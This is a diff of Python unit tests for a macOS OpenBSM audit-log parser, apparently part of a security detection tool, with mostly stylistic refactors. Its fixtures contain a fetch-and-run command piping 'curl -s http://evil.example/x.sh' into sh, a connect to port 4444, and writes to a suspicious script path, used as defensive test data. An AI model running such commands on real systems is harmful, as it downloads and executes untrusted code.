@@ -23,7 +23,7 @@ if ROOT not in sys.path:
     sys.path.insert(0, ROOT)
 
 import adapters.macos as macos_pkg
-from adapters.macos import openbsm, MacOSAdapter
+from adapters.macos import MacOSAdapter, openbsm
 from core import rules
 
 # ---------------------------------------------------------------- 固定样本
@@ -33,16 +33,16 @@ from core import rules
 #                  session id,audit id,IP,text,状态,返回码
 
 SAMPLE_EXECVE_REF = [
-    'header,133,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
-    'login,root,root,1234,1000,0,0.0.0.0,text,success,0',
+    ('header,133,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
+    'login,root,root,1234,1000,0,0.0.0.0,text,success,0'),
     'argument,0,0x00000000,execve',
     'path,/bin/zsh',
     'attribute,100555,root,wheel,0,0,0',
 ]
 
 SAMPLE_EXECVE_CURL = [
-    'header,218,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
-    'login,root,root,1234,1000,0,0.0.0.0,text,success,0',
+    ('header,218,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
+    'login,root,root,1234,1000,0,0.0.0.0,text,success,0'),
     'argument,0,0x00000000,zsh',
     'argument,1,0x00000000,-c',
     'argument,2,0x00000000,curl -s http://evil.example/x.sh | sh',
@@ -53,8 +53,8 @@ SAMPLE_EXECVE_CURL = [
 ]
 
 SAMPLE_OPEN = [
-    'header,152,11,open(2),0,Wed Nov  6 16:00:05 2026, + 42 msec, '
-    'login,root,root,2234,1000,0,0.0.0.0,text,success,0',
+    ('header,152,11,open(2),0,Wed Nov  6 16:00:05 2026, + 42 msec, '
+    'login,root,root,2234,1000,0,0.0.0.0,text,success,0'),
     'argument,0,0x00000000,0x0202',
     'path,/tmp/aegis-evil.sh',
     'attribute,100644,root,wheel,0,0,0',
@@ -63,8 +63,8 @@ SAMPLE_OPEN = [
 ]
 
 SAMPLE_CONNECT = [
-    'header,151,11,connect(2),0,Wed Nov  6 16:00:10 2026, + 7 msec, '
-    'login,root,wheel,3234,1000,0,0.0.0.0,text,success,0',
+    ('header,151,11,connect(2),0,Wed Nov  6 16:00:10 2026, + 7 msec, '
+    'login,root,wheel,3234,1000,0,0.0.0.0,text,success,0'),
     'socket-inet,2,4444,203.0.113.7',
     'return,success,0',
     'trailer,151',
@@ -120,10 +120,7 @@ class ParseRecordsTest(unittest.TestCase):
                          ['argument', 'path', 'attribute'])
 
     def test_malformed_lines_skipped(self):
-        lines = (['garbage line without commas', 'argument,0,0x1,orphan']
-                 + SAMPLE_EXECVE_REF
-                 + ['header,too,few', 'path,/should-not-leak']
-                 + SAMPLE_OPEN)
+        lines = (['garbage line without commas', 'argument,0,0x1,orphan', *SAMPLE_EXECVE_REF, 'header,too,few', 'path,/should-not-leak', *SAMPLE_OPEN])
         events = openbsm.parse_events(lines, host='h')
         self.assertEqual(len(events), 2)
         self.assertEqual([event.event_type for event in events],
@@ -132,13 +129,13 @@ class ParseRecordsTest(unittest.TestCase):
         self.assertNotIn('/should-not-leak', events[0].target.get('path', ''))
 
     def test_unknown_token_ignored(self):
-        lines = [header()] + ['mystery-token,1,2,3', 'path,/bin/zsh']
+        lines = [header(), 'mystery-token,1,2,3', 'path,/bin/zsh']
         events = openbsm.parse_events(lines)
         self.assertEqual(len(events), 1)
         self.assertEqual(events[0].target['path'], '/bin/zsh')
 
     def test_blank_and_comment_lines_skipped(self):
-        lines = ['', '   ', '# a comment'] + SAMPLE_EXECVE_REF
+        lines = ['', '   ', '# a comment', *SAMPLE_EXECVE_REF]
         events = openbsm.parse_events(lines)
         self.assertEqual(len(events), 1)
         self.assertEqual(events[0].process.name, 'zsh')
@@ -164,8 +161,7 @@ class ExecveEventTest(unittest.TestCase):
         self.assertIn('execve(2)', event.raw_id)
 
     def test_arguments_sorted_by_index(self):
-        lines = ([header()] + ['argument,2,0x0,third', 'argument,0,0x0,first',
-                               'argument,1,0x0,second', 'path,/bin/zsh'])
+        lines = ([header(), 'argument,2,0x0,third', 'argument,0,0x0,first', 'argument,1,0x0,second', 'path,/bin/zsh'])
         event = openbsm.parse_events(lines)[0]
         self.assertEqual(event.process.name, 'zsh')
         self.assertEqual(event.command_line, 'first second third')
@@ -177,14 +173,12 @@ class ExecveEventTest(unittest.TestCase):
         self.assertIn("'curl -s http://evil.example/x.sh | sh'", event.command_line)
 
     def test_argument_text_with_commas_preserved(self):
-        lines = ([header()] + ['argument,0,0x0,curl',
-                               'argument,1,0x0,http://a.example/x?y=1,z=2',
-                               'path,/usr/bin/curl'])
+        lines = ([header(), 'argument,0,0x0,curl', 'argument,1,0x0,http://a.example/x?y=1,z=2', 'path,/usr/bin/curl'])
         event = openbsm.parse_events(lines)[0]
         self.assertIn('y=1,z=2', event.command_line)
 
     def test_missing_path_uses_argv0(self):
-        lines = [header()] + ['argument,0,0x0,zsh']
+        lines = [header(), 'argument,0,0x0,zsh']
         event = openbsm.parse_events(lines)[0]
         self.assertEqual(event.process.name, 'zsh')
         self.assertEqual(event.process.path, '')
@@ -210,8 +204,7 @@ class OpenEventTest(unittest.TestCase):
         self.assertEqual(event.command_line, '')
 
     def test_open_for_read_is_other(self):
-        lines = ([header(event='open(2)')] + ['argument,0,0x0,0x0000',
-                                             'path,/etc/hosts'])
+        lines = ([header(event='open(2)'), 'argument,0,0x0,0x0000', 'path,/etc/hosts'])
         event = openbsm.parse_events(lines)[0]
         self.assertEqual(event.event_type, 'other')
         self.assertEqual(event.target['path'], '/etc/hosts')
@@ -223,8 +216,7 @@ class OpenEventTest(unittest.TestCase):
         self.assertEqual(event.target['path'], '/etc/passwd')
 
     def test_open_extended_with_ocreat_trunc(self):
-        lines = ([header(event='open_extended(2)')]
-                 + ['argument,0,0x0,0x0602', 'path,/tmp/w.sh'])
+        lines = ([header(event='open_extended(2)'), 'argument,0,0x0,0x0602', 'path,/tmp/w.sh'])
         event = openbsm.parse_events(lines)[0]
         self.assertEqual(event.event_type, 'file_create')
         self.assertEqual(event.target['flags'], '0x602')
@@ -273,8 +265,8 @@ class ConnectEventTest(unittest.TestCase):
 class InlineRecordTest(unittest.TestCase):
     def test_single_line_record(self):
         line = ','.join([
-            'header,218,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
-            'login,root,root,1234,1000,0,0.0.0.0,text,success,0',
+            ('header,218,11,execve(2),0,Wed Nov  6 16:00:00 2026, + 123 msec, '
+            'login,root,root,1234,1000,0,0.0.0.0,text,success,0'),
             'argument,0,0x00000000,zsh',
             'argument,1,0x00000000,-c',
             'argument,2,0x00000000,id',
@@ -334,7 +326,7 @@ class MacOSAdapterTest(unittest.TestCase):
 
     def _write_sample(self):
         path = os.path.join(self.tmp, 'praudit.log')
-        with io.open(path, 'w', encoding='utf-8', newline='\n') as handle:
+        with open(path, 'w', encoding='utf-8', newline='\n') as handle:
             handle.write('\n'.join(DOC_SAMPLE_LINES) + '\n')
         return path
 
